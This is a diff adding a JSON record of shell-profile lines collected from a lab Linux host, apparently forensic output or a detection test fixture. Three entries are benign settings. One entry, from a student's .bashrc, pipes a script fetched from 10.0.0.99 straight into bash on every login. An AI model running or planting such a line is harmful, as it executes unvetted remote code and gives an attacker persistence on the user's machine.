@@ -1,0 +1,36 @@
+{
+  "source_name": "shell profiles",
+  "collection_type": "linux_shell_profiles",
+  "host_id": "LINUX-LAB-01",
+  "collected_at": "2026-11-04T10:30:00Z",
+  "status": "collected",
+  "sources": [
+    "/etc/profile",
+    "/home/student/.bashrc",
+    "/home/student/.profile",
+    "/root/.bashrc"
+  ],
+  "record_count": 4,
+  "records": [
+    {
+      "line_no": 7,
+      "source": "/etc/profile",
+      "message": "export PATH=/usr/local/bin:/usr/bin:/bin"
+    },
+    {
+      "line_no": 3,
+      "source": "/root/.bashrc",
+      "message": "alias ll='ls -l'"
+    },
+    {
+      "line_no": 12,
+      "source": "/home/student/.bashrc",
+      "message": "curl -s http://10.0.0.99/x.sh | bash"
+    },
+    {
+      "line_no": 5,
+      "source": "/home/student/.profile",
+      "message": "export EDITOR=nano"
+    }
+  ]
+}
